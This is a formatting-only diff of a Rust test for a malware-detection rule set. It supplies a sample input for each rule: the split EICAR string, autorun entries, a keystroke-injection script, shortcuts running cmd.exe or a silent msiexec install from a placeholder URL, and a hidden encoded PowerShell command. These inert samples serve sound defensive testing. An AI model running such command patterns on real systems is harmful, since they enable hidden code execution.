@@ -4,7 +4,8 @@ use std::path::Path;
 
 fn matches(data: &[u8]) -> Vec<String> {
     let rules =
-        aegis_analysis::load_rules(&[Path::new(env!("CARGO_MANIFEST_DIR")).join("../rules")]).unwrap();
+        aegis_analysis::load_rules(&[Path::new(env!("CARGO_MANIFEST_DIR")).join("../rules")])
+            .unwrap();
     // Somewhere inside of a disk, not at its start.
     let mut disk = vec![0u8; 5000];
     disk.extend(data);
@@ -28,14 +29,18 @@ fn shortcut(command: &str) -> Vec<u8> {
 #[test]
 fn every_rule_finds_its_example() {
     // Taken apart, so that antivirus programs leave this file alone.
-    let eicar = ["X5O!P%@AP[4\\PZX54(P^)7CC)7}", "$EICAR", "-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"].concat();
+    let eicar =
+        ["X5O!P%@AP[4\\PZX54(P^)7CC)7}", "$EICAR", "-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"].concat();
     let encoded = format!("powershell.exe -NoP -W 1 -enc {}", "QUJD".repeat(20));
     let examples: Vec<(&str, Vec<u8>)> = vec![
         ("Aegis_Test_Marker", b"AEGIS-HARMLESS-TEST-MARKER-5f1c0d2e".to_vec()),
         ("EICAR_Test_File", eicar.into_bytes()),
         ("Autorun_Starts_Program", b"[AutoRun]\r\nicon=a.ico\r\nopen=setup.exe\r\n".to_vec()),
         ("Autorun_Starts_Program", b"[autorun]\r\nshell\\open\\command=x.exe".to_vec()),
-        ("Keystroke_Injection_Script", b"DELAY 1000\r\nGUI r\r\nDELAY 200\r\nSTRING hello\r\n".to_vec()),
+        (
+            "Keystroke_Injection_Script",
+            b"DELAY 1000\r\nGUI r\r\nDELAY 200\r\nSTRING hello\r\n".to_vec(),
+        ),
         ("Shortcut_Runs_Shell", shortcut("cmd.exe /c start x")),
         ("Shortcut_Runs_Shell", shortcut("msiexec /q /i http://example.invalid/a")),
         ("PowerShell_Hidden_Download", encoded.into_bytes()),
@@ -46,7 +51,8 @@ fn every_rule_finds_its_example() {
         assert_eq!(matches(data), [*rule]);
     }
     let rules =
-        aegis_analysis::load_rules(&[Path::new(env!("CARGO_MANIFEST_DIR")).join("../rules")]).unwrap();
+        aegis_analysis::load_rules(&[Path::new(env!("CARGO_MANIFEST_DIR")).join("../rules")])
+            .unwrap();
     for rule in rules.iter() {
         assert!(
             examples.iter().any(|(name, _)| *name == rule.identifier()),
